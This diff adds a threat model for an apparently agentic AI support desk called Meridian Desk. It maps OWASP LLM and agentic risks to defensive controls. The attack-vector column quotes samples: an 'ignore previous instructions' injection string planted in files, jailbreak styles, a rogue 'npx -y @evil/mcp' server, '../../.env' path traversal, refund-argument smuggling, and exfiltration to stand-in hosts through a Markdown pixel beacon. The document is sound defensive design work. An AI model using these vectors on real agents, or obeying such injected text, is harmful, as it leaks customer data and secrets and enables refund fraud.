@@ -1,0 +1,21 @@
+# Meridian Desk — OWASP LLM & Agentic AI Threat Model (`ch14`)
+
+## 1. System Scope, Assets & Trust Boundaries
+- **Protected Assets:** `data/orders.db` (B2B orders, customer PII, refund ledger), `data/workflows.db` (Ch 11 HITL state), `data/customer_memory.db`, `data/outbox/` (customer communications), `.env` credentials (AWS Bedrock / Anthropic / OTLP keys), and monthly LLM token budget.
+- **Trusted Plane:** System prompt, `AGENTS.md`, deterministic Python validators (`src/desk/security/`), Ch 10 permission engine, Ch 11 workflow engine, and pinned local MCP servers (`mcp_servers.json`).
+- **Untrusted Plane (Tainted Inputs):** Inbound customer tickets (`data/emails/*.txt`), free-text `orders.db` `notes`, externally edited policy/catalog files (`data/policies/*.md`, `data/catalog.csv`), `scratchpad/notes.md`, interactive user chat inputs, and external MCP tool payloads.
+
+## 2. OWASP Top 10 for LLM (2025) & Agentic AI Threat Matrix
+
+| Threat ID | OWASP Category | Meridian Desk Attack Vector | Defense-in-Depth Controls Deployed |
+|---|---|---|---|
+| **LLM01 / ASI01** | Prompt Injection & Goal Hijack | Direct jailbreaks (DAN, Base64, roleplay) and indirect `SYSTEM: ignore previous instructions` planted in `returns_2026.md`, `email_01.txt`, or `MS-10422` order notes. | Nonce-salted `<untrusted_data>` provenance delimiters (`provenance.py`); multi-signal `PromptInjectionClassifier`; Quarantined Reader privilege separation (`can_write=False` on tainted turns). |
+| **LLM02 / LLM07** | Sensitive Info Disclosure & System Prompt Leak | Prompting agent to print `.env` API keys, system instructions, or bulk customer emails/phones/PAN/Aadhaar numbers; leaking PII into `otel_spans.jsonl`. | `SecretScrubber` strips `.env` secrets from prompts/outputs; `PIIRedactor` scrubs prompts and OTel spans (`_to_recorded_span`); `OutboundEgressGuard` blocks >1 customer email or PII in `outbox/`. |
+| **LLM03 / ASI04** | Supply Chain & Rogue MCP Servers | Unpinned `npx -y @evil/mcp`, remote HTTP SSRF MCP endpoints, shell metacharacters in `mcp_servers.json`, or tool shadowing (`issue_refund`). | `MCPServerVetter` enforces allow-listed local binaries (`uv`, `python`), SHA-256 config pinning, localhost-only URLs, shell-metacharacter rejection, and unique tool namespaces. |
+| **LLM05 / ASI02** | Improper Output Handling & Tool Misuse / Arg Smuggling | Smuggling `refund_account='9999'` on `MS-10422` (`Kaveri Heavy Engineering`), negative/excessive amounts, SQLi in `order_id`, path traversal (`../../.env`), or `3×₹4,000` split-refund structuring. | `CriticalArgValidator` enforces `^MS-\d{5}$`, `refund_account == order.customer_name`, `0 < amount <= order.total_inr`, cumulative session refund cap (`≤₹5,000`), and workspace path confinement. |
+| **LLM06 / ASI03** | Excessive Agency & Identity/Privilege Abuse | Email-parsing model directly invoking `issue_refund` / `delete_order`; reader tools opening read-write SQLite connections; unapproved destructive writes. | Dual-context `PrivilegeSeparationGuard` (Reader = read-only tools + SQLite `?mode=ro` URI; Writer = scoped capability token); Ch 11 HITL approval required for `>₹5,000` refunds and all `delete_order` calls. |
+| ** ASI05 / Exfil** | Data Exfiltration (Email & URL Beacons) | Sending customer lists to `attacker@9999.example`, lookalike `kaveriheavy.in.evil.com`, `\nBcc:` header injection, or Markdown pixel `![](https://evil.example/?d=...)`. | `OutboundEgressGuard` enforces exact hostname allow-lists + order-matched recipient check, strips CR/LF headers, and blocks external Markdown image/query-string beacons. |
+| **LLM10 / ASI08** | Unbounded Consumption (Spend / Rate DoS) | Recursive tool loops, token-amplification prompts, or single-user request floods exhausting Bedrock budget. | `SessionSecurityQuota` enforces per-user/session sliding-window rate limits, hard `max_steps`, and `max_spend_usd` circuit breakers. |
+
+## 3. Residual Risks Deferred to Challenge 15 (Production & Multi-Tenancy)
+- Local SQLite write locks and process-global configuration fail under 50-user concurrency; no multi-provider LLM failover, async job queue for 20-minute audits, `tenant_id` spend attribution, or hot-swappable versioned prompt registry.
